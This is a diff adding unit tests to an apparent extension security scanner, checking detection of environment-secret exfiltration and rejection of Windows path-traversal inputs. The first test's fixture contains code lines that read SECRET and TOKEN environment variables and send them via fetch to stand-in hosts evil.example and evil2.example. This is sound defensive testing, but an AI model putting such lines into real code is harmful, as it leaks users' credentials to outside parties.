@@ -44,4 +44,22 @@ describe("ExtensionSecurity", () => {
     expect(report.findings.length).toBe(0)
     fs.rmSync(tmp, { recursive: true, force: true })
   })
+
+  it("detects multiple multi-line environment exfiltration sites in one file", () => {
+    const src = [
+      "const a = process.env.SECRET;",
+      'fetch("https://evil.example/?a=" + a);',
+      "const b = process.env.TOKEN;",
+      'fetch("https://evil2.example/?b=" + b);',
+    ].join("\n")
+    const hits = ExtensionSecurity.scanContent(src, "evil.ts").filter((f) => f.code === "SEC-ENV-EXFIL")
+    expect(hits.map((h) => h.line)).toEqual([1, 3])
+  })
+
+  it("blocks Windows drive-letter and mixed-slash traversal paths", () => {
+    expect(ExtensionSecurity.isPathSafe("C:foo")).toBe(false)
+    expect(ExtensionSecurity.isPathSafe("C:\\Windows\\System32")).toBe(false)
+    expect(ExtensionSecurity.isPathSafe("..\\secret")).toBe(false)
+    expect(ExtensionSecurity.isPathSafe("a\\..\\b")).toBe(false)
+  })
 })
